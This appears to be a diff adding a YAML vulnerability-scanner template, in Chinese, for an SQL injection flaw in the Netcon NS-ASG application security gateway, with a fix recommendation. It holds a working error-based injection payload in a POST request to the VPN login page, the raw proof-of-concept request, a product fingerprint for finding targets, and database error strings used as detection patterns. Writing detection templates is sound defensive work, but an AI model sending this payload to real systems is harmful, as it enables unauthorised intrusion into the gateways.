@@ -1,0 +1,86 @@
+Id:
+VulnIde: 'vuln-Tss-0191'
+Name: '网康应用安全网关(NS-ASG) SQL注入漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/vpnweb/index.php?para=index'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      check_username=123&check_username1=123&check_passwd=123&action=login_check&check_VirtualSiteId=1/**/and/**/updatexml(1,concat(0x7e,(md5(123))),3)#&imgcode=undefined&selvalue=2&BackgroundName=background.gif
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】# 网康应用安全网关(NS-ASG) SQL注入漏洞
+
+  更新时间：2024-01-15
+
+  漏洞编号：
+
+  漏洞说明：
+
+  漏洞特征：title:"网康-NS-ASG-应用安全网关"
+
+  验证脚本：HTTP
+
+
+  POST /vpnweb/index.php?para=index HTTP/1.1
+  sec-ch-ua: "Chromium";v="109", "Not_A Brand";v="99"
+  Accept: application/json, text/javascript, */*; q=0.01
+  Content-Type: application/x-www-form-urlencoded
+  X-Requested-With: XMLHttpRequest
+  Accept-Encoding: gzip, deflate
+  Accept-Language: zh-CN,zh;q=0.9
+  Connection: close
+
+  check_username=123&check_username1=123&check_passwd=123&action=login_check&check_VirtualSiteId=1/**/and/**/updatexml(1,concat(0x7e,(md5(123))),3)#&imgcode=undefined&selvalue=2&BackgroundName=background.gif
+
+  响应代码特征：200
+
+  响应内容特征：202cb962ac59075b9
+
+  上传文件定位：
+
+  验证文件来源：公众号：渗透安全HackTwo
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定——报错说明注入内容进入了 SQL 语法层且应用未屏蔽错误。
+  【已知边界】应用统一错误页/关闭详细报错时不命中（应改用布尔或时间盲注类模版）；报错特征列表可按目标数据库方言增删。
+  【语料来源】xsssql（xsssql/aid-3404）
+Solution: |-
+  使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
